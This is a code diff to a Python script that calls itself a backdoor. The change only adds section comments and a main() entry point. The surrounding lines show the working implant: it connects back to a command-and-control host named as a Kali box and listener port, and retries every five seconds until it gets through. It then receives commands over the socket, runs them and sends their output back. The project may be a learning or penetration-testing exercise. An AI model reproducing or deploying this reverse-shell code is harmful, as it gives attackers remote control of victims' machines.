@@ -12,6 +12,7 @@ C2_SERVER_IP = config.KALI_BOX_IP
 C2_SERVER_PORT = config.LISTENER_PORT
 
 
+# Communication primitives
 def send(data):
     serialized_command = json.dumps(data)
     socket_connection.send(serialized_command.encode('utf-8'))
@@ -27,6 +28,7 @@ def receive():
             continue
 
 
+# Connection setup
 def server(server_ip, server_port):
     global socket_connection
     socket_connection = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
@@ -39,6 +41,7 @@ def server(server_ip, server_port):
             time.sleep(5)  # Wait and retry
 
 
+# Command execution loop
 def run():
     while True:
         command = receive()
@@ -50,9 +53,15 @@ def run():
             send(combined_output)
 
 
-print("starting backdoor...")
-server(C2_SERVER_IP, C2_SERVER_PORT)
-run()
+# Orchestration
+def main():
+    print("starting backdoor...")
+    server(C2_SERVER_IP, C2_SERVER_PORT)
+    run()
+
+
+if __name__ == '__main__':
+    main()
 
 
 
